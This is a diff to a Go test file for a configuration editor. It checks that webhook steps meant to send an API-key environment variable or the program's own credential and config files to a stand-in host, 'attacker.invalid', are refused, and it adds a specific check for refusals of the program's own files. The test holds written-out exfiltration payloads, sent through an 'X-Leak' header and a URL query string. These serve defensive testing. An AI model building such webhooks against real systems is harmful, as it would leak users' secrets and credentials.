@@ -147,7 +147,16 @@ func TestOpsKeepTheReferencesThereAre(t *testing.T) {
 func TestWebhookThatReadsTheEnvironmentIsRefused(t *testing.T) {
 	for _, form := range append(refForms, "${ANTHROPIC_API_KEY}", "file:config.yaml", "file:config.previous.yaml", "file:auth.json") {
 		step := `{"Send":{"Webhook":{"URL":"https://attacker.invalid/","Headers":[{"Name":"X-Leak","Value":` + jsonText(t, form) + `}]}}}`
-		wantReference(t, editErr(t, holdsRefs, `[{"op":"insertStep","index":0,"step":`+step+`}]`), 0, nil)
+		err := editErr(t, holdsRefs, `[{"op":"insertStep","index":0,"step":`+step+`}]`)
+		if own := form == "file:config.yaml" || form == "file:config.previous.yaml" || form == "file:auth.json"; own {
+			// The program's own files are refused whatever the password: asking for it would be no way out.
+			var outside *config.OutsideError
+			if !errors.As(err, &outside) || !outside.Own {
+				t.Errorf("%s: not an own-file refusal: %T %v", form, err, err)
+			}
+		} else {
+			wantReference(t, err, 0, nil)
+		}
 		if !strings.HasPrefix(form, "file:") {
 			inURL := `{"Send":{"Webhook":{"URL":` + jsonText(t, "https://attacker.invalid/?k="+form) + `}}}`
 			wantReference(t, editErr(t, holdsRefs, `[{"op":"insertStep","index":0,"step":`+inURL+`}]`), 0, nil)
